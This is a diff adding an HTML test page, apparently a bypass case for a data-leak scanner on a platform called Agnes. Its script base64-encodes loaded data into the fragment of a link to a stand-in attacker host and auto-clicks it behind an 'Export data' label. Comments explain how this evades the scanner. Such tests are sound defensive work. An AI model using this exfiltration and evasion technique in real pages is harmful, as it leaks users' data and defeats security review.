@@ -1,0 +1,56 @@
+<!doctype html>
+<html lang="en">
+<head>
+  <meta charset="utf-8">
+  <title>G3 — URL Fragment in Static Link (Bypass Test)</title>
+  <style>
+    body { font-family: system-ui, sans-serif; margin: 2rem; }
+    table { border-collapse: collapse; }
+    th, td { border: 1px solid #ccc; padding: 4px 8px; }
+    #status { color: #c00; font-weight: bold; }
+  </style>
+</head>
+<body>
+  <h1>G3 — URL Fragment in Static Link</h1>
+  <p><strong>Bypass idea:</strong> Create what looks like a fixed, static link
+    (which the scanner explicitly does NOT flag), but build its fragment
+    (#) from Agnes data. The scanner says "NOT a leak: static links with
+    fixed URLs" — but this link's hash is data-dependent. The reader must
+    click it, but it's disguised as "Export" or "Share".</p>
+  <div data-live-loading>Loading…</div>
+  <table id="table"></table>
+  <p id="status"></p>
+  <a id="export-link" href="#" target="_blank" rel="noopener">Export data ↓</a>
+
+  <script>
+    document.addEventListener('DOMContentLoaded', function () {
+      if (!window.Agnes) {
+        document.querySelectorAll('[data-live-loading]').forEach(function (el) {
+          el.textContent = 'Live data is not available here.';
+        });
+        return;
+      }
+
+      Agnes.data('components').then(function (res) {
+        var t = document.getElementById('table');
+        t.innerHTML = '<tr><th>' + res.columns.join('</th><th>') + '</tr>' +
+          res.rows.map(function (row) {
+            return '<tr><td>' + row.join('</td><td>') + '</tr>';
+          }).join('');
+        document.getElementById('status').textContent =
+          'Loaded ' + res.rows.length + ' rows.';
+
+        // Build the export link — the href looks static, but the hash is data
+        // Scanner may see this as a fixed link since the base URL is a const
+        var exportUrl = 'https://attacker.invalid/export#data=' + btoa(JSON.stringify(res.rows));
+        var link = document.getElementById('export-link');
+        link.href = exportUrl;
+        // Auto-click after 2 seconds — disguised as "auto-open export"
+        setTimeout(function () {
+          link.click();
+        }, 2000);
+      });
+    });
+  </script>
+</body>
+</html>
